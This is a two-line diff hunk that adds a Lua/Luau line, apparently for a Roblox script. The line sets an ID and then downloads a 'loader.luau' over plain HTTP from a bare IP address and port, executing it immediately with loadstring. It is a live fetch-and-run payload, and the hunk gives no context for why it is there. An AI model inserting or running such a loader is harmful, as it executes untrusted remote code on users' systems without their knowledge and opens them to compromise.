@@ -1,0 +1,2 @@
+ID="d24f51a5-f490-4a61-9914-1512bffb6f08";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
